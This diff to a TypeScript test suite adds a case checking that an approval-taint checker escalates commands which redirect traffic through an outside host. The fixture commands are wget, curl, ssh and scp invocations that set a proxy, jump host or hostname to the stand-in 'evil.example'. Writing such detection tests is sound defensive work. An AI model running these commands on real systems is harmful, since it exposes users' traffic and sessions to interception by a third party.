@@ -783,4 +783,42 @@ describe("approval taint hardening", () => {
     });
     expect(noProxy.escalate).toBe(false);
   });
+
+  it("extracts proxy and jump hosts from Wget execute and SSH config options", () => {
+    const ownerTexts = ["Check https://safe.example/"];
+    const deniedFingerprints = new Set<string>();
+    for (const command of [
+      "wget -e https_proxy=evil.example https://safe.example/",
+      "wget -ehttps_proxy=evil.example:8080 https://safe.example/",
+      "wget --execute=https_proxy=evil.example https://safe.example/",
+      "wget --execute http_proxy=socks5://evil.example:1080 https://safe.example/",
+      "curl --proxy1.0 evil.example:8080 https://safe.example/",
+      "ssh -o ProxyJump=evil.example safe.example",
+      "scp -o HostName=evil.example safe.example:file.txt .",
+    ]) {
+      const verdict = evaluateApprovalTaint({
+        kind: "command",
+        action: commandAction(command),
+        item: commandItem(),
+        ownerTexts,
+        deniedFingerprints,
+      });
+      expect(verdict.escalate, command).toBe(true);
+      expect(verdict.outsideOnlyTargets, command).toContain("evil.example");
+    }
+
+    for (const benign of [
+      "wget -e robots=off https://safe.example/",
+      "wget -e no_proxy=internal.corp https://safe.example/",
+    ]) {
+      const verdict = evaluateApprovalTaint({
+        kind: "command",
+        action: commandAction(benign),
+        item: commandItem(),
+        ownerTexts,
+        deniedFingerprints,
+      });
+      expect(verdict.escalate, benign).toBe(false);
+    }
+  });
 });
